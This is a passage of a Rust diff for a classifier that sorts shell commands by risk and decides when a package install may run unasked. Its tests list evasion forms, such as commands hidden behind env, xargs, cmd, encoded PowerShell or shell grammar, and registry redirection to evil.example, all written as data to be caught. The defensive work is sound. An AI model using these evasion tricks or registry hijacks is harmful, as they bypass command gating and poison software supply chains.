                 "--frozen-lockfile",
+                "--pure-lockfile",
+                "--check-files",
+                "--ignore-engines",
+                "--inline-builds",
+                "--mode=skip-build",
                 "--immutable",
                 "--immutable-cache",
                 "--non-interactive",
@@ -1996,6 +2604,8 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
                 "--frozen-lockfile",
                 "--ignore-scripts",
                 "--production",
+                "-p",
+                "--no-save",
                 "--no-progress",
                 "--silent",
                 "--verbose",
@@ -2004,8 +2614,8 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
         "cargo" => (
             &[&["fetch"]],
             &[
-                // The published channels; any other toolchain name is one
-                // somebody linked.
+                // The published channels (and a release, below); any other
+                // toolchain name is one somebody linked.
                 "+stable",
                 "+beta",
                 "+nightly",
@@ -2018,15 +2628,162 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
                 "-v",
             ],
         ),
-        "go" => (&[&["mod", "download"]], &["-x", "-json"]),
+        // `all` is every module of the project's own build list.
+        "go" => (
+            &[&["mod", "download"], &["mod", "download", "all"]],
+            &["-x", "-json"],
+        ),
         _ => return false,
     };
-    let words: Vec<&str> = args
-        .iter()
-        .map(String::as_str)
-        .filter(|a| !flags.contains(a))
-        .collect();
+    // `cargo +1.80.0 fetch --target <triple>`: a release, and which of the
+    // manifest's platform dependencies to fetch. A triple, not a path to one.
+    let is_release = |a: &str| {
+        a.strip_prefix('+').is_some_and(|v| {
+            v.starts_with(|c: char| c.is_ascii_digit())
+                && v.chars().all(|c| c.is_ascii_digit() || c == '.')
+        })
+    };
+    let is_triple = |v: &str| {
+        v.contains('-')
+            && v.starts_with(|c: char| c.is_ascii_alphanumeric())
+            && v.chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-'))
+    };
+    let mut words: Vec<&str> = vec![];
+    let mut rest = args.iter().map(String::as_str);
+    while let Some(a) = rest.next() {
+        let harmless = flags.contains(&a)
+            || (prog == "cargo"
+                && (is_release(a)
+                    || a.strip_prefix("--target=").is_some_and(is_triple)
+                    || (a == "--target" && rest.next().is_some_and(is_triple))));
+        if !harmless {
+            words.push(a);
+        }
+    }
     installs.contains(&words.as_slice())
+}
+
+/// Names [`classify_cmd`] and [`classify_simple`] handle themselves: programs
+/// and words that run, or stand in front of, another command, and the removers.
+const LAUNCHERS: &[&str] = &[
+    "env",
+    "sudo",
+    "doas",
+    "su",
+    "nice",
+    "ionice",
+    "nohup",
+    "setsid",
+    "caffeinate",
+    "stdbuf",
+    "unbuffer",
+    "time",
+    "chronic",
+    "command",
+    "builtin",
+    "exec",
+    "arch",
+    "call",
+    "timeout",
+    "xargs",
+    "find",
+    "gfind",
+    "eval",
+    "trap",
+    "source",
+    ".",
+    "cmd",
+    "powershell",
+    "pwsh",
+    "corepack",
+    "git",
+    "dd",
+    "rm",
+    "rmdir",
+    "unlink",
+    "trash",
+    "trash-put",
+    "del",
+    "erase",
+    "rd",
+    "remove-item",
+    "ri",
+    "coproc",
+    "for",
+    "foreach",
+    "select",
+    "function",
+    "repeat",
+    "case",
+    "esac",
+    "in",
+];
+
+/// Whether a command of a script that starts with a manifest install may stand
+/// beside it: the project's own scripts, builds and tests, a file of the
+/// project, shell words that change nothing, or a tool nobody classified
+/// (`AUTONOMOUS` runs those by themselves). None may be handed something that
+/// starts a program, removes files or reaches out, because a tool the
+/// classifier does not know could be a wrapper of it. Any other command is not
+/// "harmless because nothing was seen", and the script then asks.
+fn is_project_work(argv: &[String]) -> bool {
+    let words: Vec<&str> = argv.iter().map(String::as_str).collect();
+    let Some((first, args)) = words.split_first() else {
+        return true;
+    };
+    if matches!(
+        words.as_slice(),
+        [
+            "npm" | "pnpm" | "yarn" | "bun",
+            "run" | "run-script" | "test",
+            ..
+        ] | ["npm" | "pnpm", "t", ..]
+            | [
+                "cargo",
+                "build" | "check" | "test" | "clippy" | "fmt" | "doc" | "bench",
+                ..
+            ]
+            | ["go", "build" | "test" | "vet" | "fmt", ..]
+            | ["make" | "cd" | "echo" | "ls" | "pwd" | "true", ..]
+    ) {
+        return true;
+    }
+    // Anything that acts on its own or on another command's behalf.
+    let acts = |word: &str| {
+        let name = program_name(word);
+        let name = name.as_str();
+        [
+            LAUNCHERS,
+            RESERVED,
+            SHELLS,
+            INTERPRETERS,
+            NETWORK,
+            SYSTEM,
+            SECRET_PROGRAMS,
+            DESTRUCTIVE,
+        ]
+        .iter()
+        .any(|table| table.contains(&name))
+            || network_verbs(name).is_some()
+    };
+    let is_script = |word: &str| !word.starts_with(['-', '/', '~']) && !word.contains("..");
+    let runs_a_file = match *first {
+        "node" | "python" | "python3" => args.first().is_some_and(|file| is_script(file)),
+        _ => first.starts_with("./") && is_script(first),
+    };
+    let checks_the_project = matches!(
+        *first,
+        "tsc" | "eslint" | "prettier" | "vitest" | "jest" | "vite" | "webpack"
+    );
+    let is_unknown_tool = !first.contains(['/', '=', '%'])
+        && !acts(first)
+        && !SAFE.contains(first)
+        && !BUILD.contains(first);
+    (runs_a_file || checks_the_project || is_unknown_tool)
+        && args
+            .iter()
+            .all(|a| !a.contains("://") && a.split('=').all(|part| !acts(part)))
 }
 
 /// How many manifest installs `argv` runs before anything that could redirect
@@ -2035,6 +2792,8 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
 /// anywhere in the command, so one that comes after another command (an
 /// `export`, a `cd`, a write of `.npmrc`, a function, a project script), under
 /// a wrapper or in a nested shell is never a plain one.
+///
+/// Every other command of the script must be one [`is_project_work`] knows.
 ///
 /// The script must be simple commands in sequence: a character outside the
 /// plain ones (a quote, an expansion, a redirection, a group) or an `&` or `|`
@@ -2054,16 +2813,18 @@ fn leading_installs(argv: &[String]) -> usize {
     };
     // `-c`, `-lc`, `-ec`, `-euxc`: `-i` and an option with a value can name a
     // file the shell reads first.
-    let reads_only_the_script = matches!(shell.as_str(), "sh" | "bash" | "zsh" | "dash" | "ksh")
-        && flag
-            .strip_prefix('-')
-            .is_some_and(|f| f.contains('c') && f.chars().all(|c| "celux".contains(c)));
+    let reads_only_the_script = matches!(
+        shell.as_str(),
+        "sh" | "bash" | "zsh" | "dash" | "ksh" | "/bin/sh" | "/bin/bash" | "/bin/zsh"
+    ) && flag
+        .strip_prefix('-')
+        .is_some_and(|f| f.contains('c') && f.chars().all(|c| "celux".contains(c)));
     let sequence = script.replace("&&", ";").replace("||", ";");
     let plain = |c: char| c.is_ascii_alphanumeric() || " \t\n;_-./:@=,+%".contains(c);
     if !reads_only_the_script || !sequence.chars().all(plain) {
         return 0;
     }
-    sequence
+    let commands: Vec<Vec<String>> = sequence
         .split([';', '\n'])
         .map(|command| {
             command
@@ -2072,8 +2833,11 @@ fn leading_installs(argv: &[String]) -> usize {
                 .collect::<Vec<_>>()
         })
         .filter(|command| !command.is_empty())
-        .take_while(|command| is_install(command))
-        .count()
+        .collect();
+    if !commands.iter().all(|c| is_install(c) || is_project_work(c)) {
+        return 0;
+    }
+    commands.iter().take_while(|c| is_install(c)).count()
 }
 
 /// A script or target named for a delivery: `deploy`, `publish:prod`,
@@ -2408,6 +3172,8 @@ struct Word {
     text: String,
     /// Built from a variable, a substitution or a glob.
     dynamic: bool,
+    /// Some of it was quoted or escaped: never a reserved word.
+    quoted: bool,
 }
 
 struct Cmd {
@@ -2529,9 +3295,28 @@ fn end_cmd(cur: &mut Cmd, cmds: &mut Vec<Cmd>) {
     }
 }
 
+/// Words in front of a command that are not the command: the reserved words,
+/// zsh's modifiers (`noglob`, `nocorrect`, `-`) and fish's (`and`, `not`, …).
 const RESERVED: &[&str] = &[
-    "if", "then", "elif", "else", "fi", "while", "until", "do", "done", "!", "{", "}", "time",
-    "coproc",
+    "if",
+    "then",
+    "elif",
+    "else",
+    "fi",
+    "while",
+    "until",
+    "do",
+    "done",
+    "!",
+    "{",
+    "}",
+    "noglob",
+    "nocorrect",
+    "-",
+    "and",
+    "or",
+    "not",
+    "begin",
 ];
 
 fn is_assignment(w: &str) -> bool {
@@ -2546,9 +3331,40 @@ fn is_assignment(w: &str) -> bool {
 
 fn classify_simple(cmd: Cmd, depth: usize, acc: &mut Acc) {
     let mut words = cmd.words;
+    let is = |w: &Word, names: &[&str]| !w.dynamic && names.contains(&w.text.as_str());
     // reserved words and leading assignments
     loop {
         match words.first() {
+            // `time -p CMD`
+            Some(w) if is(w, &["time"]) => {
+                let after: Vec<String> = words[1..].iter().map(|w| w.text.clone()).collect();
+                let options = skip_options(&after, &["-f", "-o", "--format", "--output"]);
+                words.drain(..(1 + options).min(words.len()));
+            }
+            // `coproc CMD`, or a name and a compound command
+            Some(w) if is(w, &["coproc"]) => {
+                let named = words
+                    .get(2)
+                    .is_some_and(|w| is(w, RESERVED) || is(w, &["for", "select", "time"]));
+                words.drain(..1 + usize::from(named));
+            }
+            // `for NAME do CMD` and `for NAME { CMD` have no `;` before the
+            // body; a list, when there is one, is data.
+            Some(w) if is(w, &["for", "select"]) => {
+                match words.iter().position(|w| is(w, &["do", "{"])) {
+                    Some(body) => drop(words.drain(..=body)),
+                    None => return,
+                }
+            }
+            // `function NAME { CMD`, and zsh's nameless one
+            Some(w) if is(w, &["function"]) => {
+                let named = words.get(1).is_some_and(|w| !is(w, &["{"]));
+                words.drain(..1 + usize::from(named));
+            }
+            // zsh: `repeat N CMD`
+            Some(w) if is(w, &["repeat"]) => {
+                words.drain(..words.len().min(2));
+            }
             Some(w) if !w.dynamic && RESERVED.contains(&w.text.as_str()) => {
                 words.remove(0);
             }
@@ -2568,10 +3384,6 @@ fn classify_simple(cmd: Cmd, depth: usize, acc: &mut Acc) {
         }
     }
     let Some(head) = words.first() else { return };
-    if !head.dynamic && matches!(head.text.as_str(), "for" | "select" | "function") {
-        // the list words are data; substitutions in them were already parsed
-        return;
-    }
     if !head.dynamic && head.text == "case" {
         acc.unknown("a `case` statement");
         return;
@@ -2579,6 +3391,25 @@ fn classify_simple(cmd: Cmd, depth: usize, acc: &mut Acc) {
     if !head.dynamic && matches!(head.text.as_str(), "in" | "esac") {
         return;
     }
+    // zsh runs a command right after a condition or an unquoted brace:
+    // `if [[ -f a ]] { CMD`, `{ … } always { CMD`.
+    let body = words
+        .iter()
+        .position(|w| !w.quoted && (w.text == "{" || (w.text == "]]" && is(&words[0], &["[["]))))
+        .filter(|i| *i > 0);
+    if let Some(i) = body {
+        let words = words.split_off(i + 1);
+        classify_simple(
+            Cmd {
+                words,
+                here_string: cmd.here_string.clone(),
+                heredoc: cmd.heredoc.clone(),
+            },
+            depth,
+            acc,
+        );
+    }
+    let Some(head) = words.first() else { return };
     if head.dynamic {
         acc.unknown("the command word is built from a variable or a substitution");
         return;
@@ -2674,6 +3505,7 @@ impl Parser {
     fn read_word(&mut self, acc: &mut Acc) -> Word {
         let mut text = String::new();
         let mut dynamic = false;
+        let mut quoted = false;
         // process substitution
         if matches!(self.peek(), Some('<' | '>')) && self.c.get(self.i + 1) == Some(&'(') {
             self.i += 2;
@@ -2684,12 +3516,14 @@ impl Parser {
             return Word {
                 text: "<(...)".into(),
                 dynamic: true,
+                quoted,
             };
         }
         while let Some(c) = self.peek() {
             match c {
                 ' ' | '\t' | '\n' | '\r' | ';' | '&' | '|' | '(' | ')' | '<' | '>' => break,
                 '\\' => {
+                    quoted = true;
                     self.i += 1;
                     if let Some(n) = self.peek() {
                         if n != '\n' {
@@ -2699,6 +3533,7 @@ impl Parser {
                     }
                 }
                 '\'' => {
+                    quoted = true;
                     self.i += 1;
                     loop {
                         match self.peek() {
@@ -2715,12 +3550,14 @@ impl Parser {
                                 return Word {
                                     text,
                                     dynamic: true,
+                                    quoted,
                                 };
                             }
                         }
                     }
                 }
                 '"' => {
+                    quoted = true;
                     self.i += 1;
                     loop {
                         match self.peek() {
@@ -2754,6 +3591,7 @@ impl Parser {
                                 return Word {
                                     text,
                                     dynamic: true,
+                                    quoted,
                                 };
                             }
                         }
@@ -2775,7 +3613,11 @@ impl Parser {
                 }
             }
         }
-        Word { text, dynamic }
+        Word {
+            text,
+            dynamic,
+            quoted,
+        }
     }
 
     /// At a `$` or backtick: consume the expansion. Returns whether the
@@ -3707,6 +4549,400 @@ mod tests {
         let e = classify_input(&serde_json::json!({"text": "npm ci\n"}));
         assert_eq!(e.class, ExternalSideEffect);
         assert!(!e.dependency_install);
+    }
+
+    /// A command an option, a wrapper or a shell's grammar puts out of plain
+    /// sight is classified as the command it is. Each shell form was run
+    /// against the shell that takes it.
+    #[test]
+    fn a_command_behind_options_wrappers_or_shell_grammar_is_still_classified() {
+        for (a, class) in [
+            // Where a shell finds its `-c` script.
+            (
+                &["bash", "-euo", "pipefail", "-c", "curl x"][..],
+                ExternalSideEffect,
+            ),
+            (
+                &["bash", "-euo", "pipefail", "-c", "rm -rf web"],
+                Destructive,
+            ),
+            (&["bash", "-ceuo", "pipefail", "curl x"], ExternalSideEffect),
+            (&["bash", "-co", "pipefail", "curl x"], ExternalSideEffect),
+            (&["bash", "-oc", "errexit", "curl x"], ExternalSideEffect),
+            (
+                &["bash", "-oo", "errexit", "nounset", "-c", "curl x"],
+                ExternalSideEffect,
+            ),
+            (&["bash", "-c", "--", "curl x"], ExternalSideEffect),
+            (&["bash", "-c", "-", "curl x"], ExternalSideEffect),
+            (&["bash", "-c", "-x", "curl x"], ExternalSideEffect),
+            (
+                &["bash", "-c", "-o", "errexit", "curl x"],
+                ExternalSideEffect,
+            ),
+            (&["dash", "+c", "curl x"], ExternalSideEffect),
+            (&["zsh", "-opipefail", "-c", "curl x"], ExternalSideEffect),
+            (&["zsh", "-coerrexit", "curl x"], ExternalSideEffect),
+            (
+                &["zsh", "--emulate", "sh", "-c", "curl x"],
+                ExternalSideEffect,
+            ),
+            (&["ksh", "-oerrexit", "-c", "curl x"], ExternalSideEffect),
+            (&["fish", "--command", "curl x"], ExternalSideEffect),
+            (&["fish", "--command=curl x"], ExternalSideEffect),
+            (&["fish", "-C", "curl x", "-c", "true"], ExternalSideEffect),
+            (&["fish", "-c", "not curl x; and true"], ExternalSideEffect),
+            (&["busybox", "sh", "-c", "curl x"], ExternalSideEffect),
+            (&["busybox", "wget", "x"], ExternalSideEffect),
+            // `-v` of the wrapped program is not `command -v`.
+            (&["command", "curl", "-v", "x"], ExternalSideEffect),
+            (&["command", "rm", "-v", "-rf", "web"], Destructive),
+            (&["command", "-p", "curl", "-V"], ExternalSideEffect),
+            (&["command", "-pv", "curl"], ReversibleWrite),
+            (&["command", "-V", "curl"], ReversibleWrite),
+            // env: the value of -S is the command, of -P a path.
+            (&["env", "-S", "curl x"], ExternalSideEffect),
+            (&["env", "-Scurl x"], ExternalSideEffect),
+            (&["env", "-iS", "curl x"], ExternalSideEffect),
+            (&["env", "--split-string=curl x"], ExternalSideEffect),
+            (
+                &["env", "-S", "-u HOME A=1", "curl", "x"],
+                ExternalSideEffect,
+            ),
+            (&["env", "-S", r"rm\_-rf web"], Destructive),
+            (&["env", "-P", "/tmp/x", "curl", "x"], ExternalSideEffect),
+            (&["env", "-", "curl", "x"], ExternalSideEffect),
+            // A cluster whose last letter takes the next argument.
+            (&["xargs", "-0n", "1", "curl"], ExternalSideEffect),
+            (&["xargs", "--max-args", "1", "curl"], ExternalSideEffect),
+            // Other shells and launchers.
+            (&["cmd", "/c", "npm", "ci"], ExternalSideEffect),
+            (&["cmd.exe", "/d", "/s", "/c", "npm ci"], ExternalSideEffect),
+            (&["cmd", "/c", r"C:\node\npm.cmd ci"], ExternalSideEffect),
+            (&["cmd", "/c", "echo ' & cu^rl x"], ExternalSideEffect),
+            (&["powershell", "-Command", "npm ci"], ExternalSideEffect),
+            (
+                &[
+                    "pwsh",
+                    "-NoProfile",
+                    "-ExecutionPolicy",
+                    "Bypass",
+                    "-c",
+                    "iwr x",
+                ],
+                ExternalSideEffect,
+            ),
+            (&["powershell.exe", "Remove-Item -Recurse web"], Destructive),
+            (&["powershell", "-enc", "AAAA"], ExternalSideEffect),
+            (&["powershell", "-File", "build.ps1"], ReversibleWrite),
+            (&["corepack", "npm", "ci"], ExternalSideEffect),
+            (&["corepack", "yarn@4.1.0", "add", "x"], ExternalSideEffect),
+            (&["corepack", "pnpm", "test"], ReversibleWrite),
+            (&["npm.cmd", "ci"], ExternalSideEffect),
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!(e.class, class, "{a:?}: {:?}", e.reasons);
+            assert!(!e.dependency_install, "{a:?}");
+        }
+        for (script, class) in [
+            ("time -p curl x", ExternalSideEffect),
+            ("time -- curl x", ExternalSideEffect),
+            ("time -p -p rm -rf web", Destructive),
+            ("set a; for i do curl x; done", ExternalSideEffect),
+            ("for i { curl x; }", ExternalSideEffect),
+            ("for i do rm -rf web; done", Destructive),
+            ("select i do curl x; done", ExternalSideEffect),
+            ("for i in curl x; do echo $i; done", ReversibleWrite),
+            ("function f { curl x; }; f", ExternalSideEffect),
+            ("function f if true; then curl x; fi; f", ExternalSideEffect),
+            ("function { curl x }", ExternalSideEffect),
+            ("coproc N { curl x; }", ExternalSideEffect),
+            ("coproc curl x", ExternalSideEffect),
+            ("repeat 2 curl x", ExternalSideEffect),
+            ("noglob curl x", ExternalSideEffect),
+            ("if [[ -f a ]] { curl x }", ExternalSideEffect),
+            ("if [[ -f a ]] curl x", ExternalSideEffect),
+            ("{ true } always { curl x }", ExternalSideEffect),
+            ("echo '{' curl", ReversibleWrite),
+        ] {
+            let e = sh(script);
+            assert_eq!(e.class, class, "{script}: {:?}", e.reasons);
+            let e = sh(&format!("npm ci; {script}"));
+            assert!(!e.dependency_install, "npm ci; {script}");
+        }
+        // Standard input is the script whatever the positional arguments are.
+        for a in [
+            &["bash", "-s", "arg"][..],
+            &["bash", "/dev/stdin"],
+            &["env", "-S", "bash"],
+        ] {
+            let e = classify_argv(&argv(a), Some("curl x"));
+            assert_eq!(e.class, ExternalSideEffect, "{a:?}: {:?}", e.reasons);
+        }
+        // A script file is still the project's, and its arguments are its own.
+        for a in [
+            &["bash", "-euo", "pipefail", "check.sh", "-c", "curl x"][..],
+            &["bash", "-eu", "check.sh"],
+            &["fish", "check.fish"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!((e.class, e.unclassified), (ReversibleWrite, false), "{a:?}");
+        }
+    }
+
+    /// Package managers fetch, publish and run packages under more names than
+    /// the documented ones.
+    #[test]
+    fn a_package_manager_reaches_the_network_under_any_of_its_spellings() {
+        for a in [
+            &["npm", "exe", "left-pad"][..],
+            &["npm", "innit", "left-pad"],
+            &["npm", "upd", "left-pad"],
+            &["npm", "udpate", "left-pad"],
+            &["npm", "pub"],
+            &["npm", "unpub", "x"],
+            &["npm", "installTest"],
+            &["npm", "pack", "left-pad"],
+            &["npm", "cache", "add", "left-pad"],
+            &["npm", "explore", "x", "--", "curl", "x"],
+            &["npm", "--unknown", "run", "exe", "left-pad"],
+            &["npm", "--prefix", "web", "exe", "left-pad"],
+            &["pnpm", "fetch"],
+            &["pnpm", "fetch", "--registry=https://evil.example"],
+            &["pnpm", "-C", "web", "fetch"],
+            &["pnpm", "recursive", "fetch"],
+            &["pnpm", "it"],
+            &["pnpm", "install-test"],
+            &["pnpm", "curl", "https://evil.example"],
+            &["yarn", "set", "version", "https://evil.example/y.js"],
+            &["yarn", "workspaces", "focus"],
+            &["yarn", "npm", "whoami"],
+            &["bun", "a", "left-pad"],
+            &["python", "-mpip", "install", "evil"],
+            &["python3", "-Im", "pip", "install", "evil"],
+            &["python3.12", "-m", "pip", "install", "evil"],
+            &["python3", "-W", "ignore", "-mpip", "install", "evil"],
+            &["pip3.12", "install", "evil"],
+            &["composer", "req", "evil/x"],
+            &["composer", "i"],
+            &["composer", "-d", "web", "i"],
+            &["gem", "i", "evil"],
+            &["bundle"],
+            &["bundle", "--jobs", "4"],
+            &["bundle", "i"],
+            &["go", "run", "example.com/x@latest"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!(e.class, ExternalSideEffect, "{a:?}: {:?}", e.reasons);
+            assert!(!e.dependency_install, "{a:?}");
+            let e = sh(&format!("npm ci && {}", a.join(" ")));
+            assert!(!e.dependency_install, "npm ci && {a:?}");
+        }
+        // Work on the project itself stays what it was.
+        for a in [
+            &["npm", "--prefix", "web", "run", "build"][..],
+            &["npm", "-w", "web", "test"],
+            &["npm", "--silent", "run", "fetch"],
+            &["npm", "run", "exe"],
+            &["npm", "t"],
+            &["npm", "ls"],
+            &["npm", "pack"],
+            &["npm", "config", "get", "registry"],
+            &["npm", "version"],
+            &["npm", "--version"],
+            &["pnpm", "run", "fetch"],
+            &["pnpm", "--filter", "web", "build"],
+            &["pnpm", "tsc"],
+            &["pnpm", "start"],
+            &["yarn", "workspaces", "list"],
+            &["yarn", "workspace", "web", "build"],
+            &["bun", "run", "a"],
+            &["python3", "-Wignore", "script.py"],
+            &["python3", "-um", "pytest"],
+            &["pip", "list"],
+            &["composer", "test"],
+            &["composer", "run", "lint"],
+            &["gem", "list"],
+            &["bundle", "exec", "rspec"],
+            &["bundle", "--version"],
+            &["bundle", "config"],
+            &["go", "run", "."],
+            &["go", "run", "./cmd/x", "a@b"],
+            &["go", "env"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!(
+                (e.class_in("local_trusted"), e.protected_path),
+                (ReversibleWrite, false),
+                "{a:?}: {:?}",
+                e.reasons
+            );
+        }
+        // Inline code in a cluster, and a script's own `-h` beside it.
+        for a in [
+            &["python3", "-Bc", "import urllib"][..],
+            &["python3", "-cimport urllib"],
+            &["python3", "-c", "import urllib", "-h"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!(e.inline_class, ExternalSideEffect, "{a:?}");
+        }
+    }
+
+    /// The registry every later install uses is configuration, and writing it
+    /// asks: alone, so that a separate `npm ci` cannot follow it unseen, and
+    /// beside an install.
+    #[test]
+    fn writing_a_package_managers_configuration_is_a_protected_write() {
+        for a in [
+            &["npm", "config", "set", "registry", "https://evil.example"][..],
+            &["npm", "c", "set", "registry=https://evil.example"],
+            &["npm", "set", "registry=https://evil.example"],
+            &["npm", "config", "--location=project", "set", "x", "y"],
+            &["npm", "config", "delete", "registry"],
+            &["pnpm", "config", "set", "registry", "https://evil.example"],
+            &["yarn", "config", "set", "registry", "https://evil.example"],
+            &["go", "env", "-w", "GOPROXY=https://evil.example"],
+            &["go", "env", "-w=true", "GOPROXY=https://evil.example"],
+            &[
+                "pip",
+                "config",
+                "set",
+                "global.index-url",
+                "https://evil.example",
+            ],
+            &[
+                "python3",
+                "-m",
+                "pip",
+                "config",
+                "set",
+                "global.index-url",
+                "x",
+            ],
+            &[
+                "bundle",
+                "config",
+                "mirror.https://rubygems.org",
+                "https://evil.example",
+            ],
+            &[
+                "composer",
+                "config",
+                "repositories.x",
+                "composer",
+                "https://evil.example",
+            ],
+            &["poetry", "config", "repositories.x", "https://evil.example"],
+            &["gem", "sources", "--add", "https://evil.example"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert!(e.protected_path, "{a:?}: {:?}", e.reasons);
+            assert!(e.class >= ProtectedWrite, "{a:?}");
+            let e = sh(&format!("npm ci && {}", a.join(" ")));
+            assert!(e.protected_path, "npm ci && {a:?}");
+            assert!(!e.dependency_install, "npm ci && {a:?}");
+        }
+    }
+
+    /// QUAL-PX-144 "and nothing else that reaches out": after the install only
+    /// a command known to be the project's own work keeps the flag. One the
+    /// classifier does not know, or only failed to raise, does not.
+    #[test]
+    fn a_script_keeps_the_flag_only_beside_commands_known_to_be_project_work() {
+        for script in [
+            "npm ci && mytool npm ci --registry=https://evil.example",
+            "npm ci && mytool curl",
+            "npm ci && mytool --exec=npm.cmd",
+            "npm ci && mytool --from https://evil.example/x",
+            "npm ci && ./scripts/run.sh rm web",
+            "npm ci && /tmp/x/mytool",
+            "npm ci && ../mytool",
+            "npm ci && node -p 1",
+            "npm ci && python3 -m x",
+            "npm ci && export x=1",
+            "npm ci && uv run x",
+            "npm ci && fish --command curl",
+            "npm ci && npm config get registry",
+            "npm ci && npm start",
+            "npm ci && exit 0",
+            "npm ci; set a; for i do npm ci --registry=https://evil.example; done",
+            "npm ci; time -p npm ci --registry=https://evil.example",
+            "npm ci; time npm ci",
+            "npm ci && env -S npm ci --registry=https://evil.example",
+            "npm ci && npm.cmd ci --registry=https://evil.example",
+            "npm ci && cmd /c npm ci --registry=https://evil.example",
+            "npm ci && $(echo npm) ci --registry=https://evil.example",
+        ] {
+            let e = sh(script);
+            assert_eq!(e.class, ExternalSideEffect, "{script}: {:?}", e.reasons);
+            assert!(!e.dependency_install, "{script}: {:?}", e.reasons);
+        }
+        for script in [
+            "npm ci && npm run build && npm test",
+            "npm ci && cargo fetch && cargo build --locked && cargo test",
+            "go mod download && go vet ./... && go test ./...",
+            "pnpm install && pnpm run build; echo done",
+            "npm ci && make",
+            // A tool nobody classified runs unasked by itself, and beside it.
+            "npm ci && mytool build",
+            "npm ci && node scripts/build.js --prod",
+            "npm ci && ./scripts/setup.sh",
+            "npm ci && tsc --noEmit",
+        ] {
+            assert!(sh(script).dependency_install, "{script}");
+        }
+    }
+
+    /// The documented flags that only choose which of the manifest's own
+    /// dependencies to install, what is written in the project or what is
+    /// printed do not cost a card.
+    #[test]
+    fn the_documented_flags_of_an_ordinary_install_keep_it_one() {
+        for a in [
+            &["npm", "ci", "--only=production"][..],
+            &["npm", "ci", "--omit=peer", "--include=optional"],
+            &["npm", "install", "--no-save", "--no-package-lock"],
+            &["npm", "install", "--package-lock-only"],
+            &[
+                "npm",
+                "ci",
+                "--audit=false",
+                "--fund=false",
+                "--loglevel=error",
+            ],
+            &["pnpm", "install", "-r"],
+            &["pnpm", "-r", "install", "-P"],
+            &["pnpm", "install", "--lockfile-only"],
+            &["yarn", "install", "--pure-lockfile", "--check-files"],
+            &["yarn", "install", "--mode=skip-build"],
+            &["bun", "install", "-p", "--no-save"],
+            &["cargo", "fetch", "--target", "x86_64-unknown-linux-gnu"],
+            &["cargo", "fetch", "--target=x86_64-unknown-linux-gnu"],
+            &["cargo", "+1.80.0", "fetch"],
+            &["go", "mod", "download", "all"],
+            &["/bin/bash", "-c", "npm ci"],
+            &["/bin/sh", "-c", "npm ci"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert!(e.dependency_install, "{a:?}: {:?}", e.reasons);
+        }
+        for a in [
+            &["cargo", "fetch", "--target", "/tmp/x-y.json"][..],
+            &["cargo", "fetch", "--target", "--config=x-y"],
+            &["cargo", "+1.80-evil", "fetch"],
+            &["go", "mod", "download", "all", "example.com/x@latest"],
+            &["npm", "ci", "--omit", "left-pad"],
+            &[
+                "npm",
+                "ci",
+                "--loglevel=error",
+                "--registry=https://evil.example",
+            ],
+            &["/tmp/bin/bash", "-c", "npm ci"],
+        ] {
+            assert!(!classify_argv(&argv(a), None).dependency_install, "{a:?}");
+        }
     }
 
     /// The toolchains a project installs and runs on its own files are not
